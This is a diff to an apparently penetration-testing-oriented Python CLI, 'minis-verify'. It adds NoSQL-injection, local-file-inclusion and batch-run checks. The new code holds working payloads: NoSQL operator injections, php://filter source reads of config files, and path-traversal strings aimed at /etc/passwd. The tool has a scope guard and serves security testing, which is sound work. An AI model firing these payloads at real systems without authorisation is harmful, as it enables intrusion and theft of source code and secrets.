@@ -11,6 +11,9 @@
   minis-verify ssti <url> [--param name]        模板注入（{{7*7}}=49 求值）
   minis-verify crlf <url> [--param next]        CRLF / 响应头注入
   minis-verify xxe  <url> [--param data]        XXE（走 minis-oob，需已配置）
+  minis-verify nosql <url> [--param user]      NoSQL 注入（布尔对 + JSON 操作符）
+  minis-verify lfi   <url> [--param file]      文件包含（php filter 读源码 / passwd）
+  minis-verify batch <清单文件>                批量跑（每行：检查 目标 [参数]）
   minis-verify jwt <token>
   minis-verify bucket <名字...>
 
@@ -502,7 +505,8 @@ def verdict(name, target, findings, base, record=True):
         # 有 OOB 或原文证据即 confirmed；只有差异/时间差算 likely
         strong = any(f["type"] in ("error", "reflected-raw", "path-traversal", "open-redirect",
                                    "cmdi-oob", "ssrf-oob", "default-cred", "open-bucket",
-                                   "ssti-eval", "crlf-inject", "xxe-oob")
+                                   "ssti-eval", "crlf-inject", "xxe-oob", "nosql-bool",
+                                   "lfi-filter", "lfi-passwd")
                      for f in findings)
         level = "confirmed" if strong else "likely"
     else:
@@ -604,9 +608,128 @@ def cmd_xxe(args):
     return verdict("XXE", url, findings, base)
 
 
+def cmd_nosql(args):
+    pos = positional(args)
+    if not pos:
+        die("用法: minis-verify nosql <url> --param user")
+    url = pos[0]
+    param = opt(args, "--param", "user")
+    scope_guard(url)
+    base = request(*build(url, param, "minis1"))
+    pairs = [("'||'1'=='1", "'||'1'=='2"),
+             ('{"$ne":""}', '{"$eq":"minis-none"}'),
+             ('{"$gt":""}', '{"$lt":""}'),
+             ("[$ne]=1", "[$eq]=minis-none")]
+    findings = []
+    for t, f in pairs:
+        rt = request(*build(url, param, t))
+        rf = request(*build(url, param, f))
+        if not rt["status"] or not rf["status"]:
+            continue
+        diff = abs(len(rt["body"]) - len(rf["body"]))
+        if rt["status"] != rf["status"] or diff > max(40, len(base["body"]) * 0.12):
+            findings.append({"type": "nosql-bool", "true": t, "false": f,
+                             "status": "%s/%s" % (rt["status"], rf["status"]), "len_diff": diff})
+            break
+    return verdict("NoSQL 注入", url, findings, base)
+
+
+def cmd_lfi(args):
+    pos = positional(args)
+    if not pos:
+        die("用法: minis-verify lfi <url> --param file")
+    url = pos[0]
+    param = opt(args, "--param", "file")
+    scope_guard(url)
+    base = request(*build(url, param, "index"))
+    findings = []
+    # 1) php filter 读源码，返回 base64
+    for p in ("php://filter/convert.base64-encode/resource=index.php",
+              "php://filter/convert.base64-encode/resource=../index.php",
+              "php://filter/read=convert.base64-encode/resource=config.php"):
+        r = request(*build(url, param, p))
+        body = text(r).strip()
+        m = re.search(r"[A-Za-z0-9+/]{40,}={0,2}", body)
+        if m:
+            try:
+                dec = base64.b64decode(m.group(0) + "=" * (-len(m.group(0)) % 4)).decode("utf-8", "replace")
+            except Exception:
+                dec = ""
+            if "<?php" in dec or "<?=" in dec:
+                findings.append({"type": "lfi-filter", "payload": p, "status": r["status"],
+                                 "evidence": dec[:80]})
+                break
+    # 2) 直接读 /etc/passwd
+    if not findings:
+        for p in ("../../../../etc/passwd", "....//....//....//etc/passwd",
+                  "..%2f..%2f..%2f..%2fetc%2fpasswd", "/etc/passwd%00"):
+            r = request(*build(url, param, p))
+            if "root:x:0:0" in text(r):
+                findings.append({"type": "lfi-passwd", "payload": p, "status": r["status"],
+                                 "evidence": "root:x:0:0"})
+                break
+    return verdict("本地文件包含", url, findings, base)
+
+
+BATCH_CHECKS = {"sqli", "xss", "ssti", "crlf", "xxe", "redirect", "traversal", "ssrf",
+                "cmdi", "creds", "nosql", "lfi", "jwt", "bucket"}
+
+
+def cmd_batch(args):
+    pos = positional(args)
+    if not pos:
+        die("用法: minis-verify batch <清单文件>（每行：检查 目标 [参数]）")
+    path = pos[0]
+    if not os.path.exists(path):
+        die("文件不存在: " + path)
+    tasks = []
+    with open(path, encoding="utf-8", errors="replace") as f:
+        for line in f:
+            line = line.split("#")[0].strip()
+            if not line:
+                continue
+            parts = line.split()
+            if len(parts) < 2:
+                continue
+            check, target = parts[0], parts[1]
+            param = parts[2] if len(parts) > 2 else None
+            if check not in BATCH_CHECKS:
+                out("! 跳过未知检查: " + check)
+                continue
+            tasks.append((check, target, param))
+    if not tasks:
+        return out("清单里没有可执行的行")
+    results = []
+    for check, target, param in tasks:
+        argv = [check, target]
+        if param:
+            argv += ["--param", param]
+        global JSON_OUT
+        keep, JSON_OUT = JSON_OUT, False
+        try:
+            r = CMDS[check](argv[1:])
+        except SystemExit:
+            r = None
+        except Exception as e:
+            r = {"check": check, "target": target, "verdict": "error", "error": str(e)}
+        JSON_OUT = keep
+        if isinstance(r, dict):
+            results.append(r)
+            out("  → %s %s %s%s" % (check, target, (r.get("verdict") or "?").upper(),
+                                   ("（" + r["error"] + "）") if r.get("error") else ""))
+    ok = [r for r in results if r.get("verdict") in ("confirmed", "likely")]
+    if JSON_OUT:
+        return jout({"total": len(results), "hit": len(ok), "results": results})
+    out("")
+    out("批量完成：%d 项，命中 %d 项" % (len(results), len(ok)))
+    for r in ok:
+        out("  [%s] %s %s" % (r.get("verdict"), r.get("check"), r.get("target")))
+
+
 CMDS = {"sqli": cmd_sqli, "xss": cmd_xss, "redirect": cmd_redirect, "traversal": cmd_traversal,
         "ssrf": cmd_ssrf, "cmdi": cmd_cmdi, "creds": cmd_creds, "jwt": cmd_jwt, "bucket": cmd_bucket,
-        "ssti": cmd_ssti, "crlf": cmd_crlf, "xxe": cmd_xxe}
+        "ssti": cmd_ssti, "crlf": cmd_crlf, "xxe": cmd_xxe,
+        "nosql": cmd_nosql, "lfi": cmd_lfi, "batch": cmd_batch}
 
 
 def main():
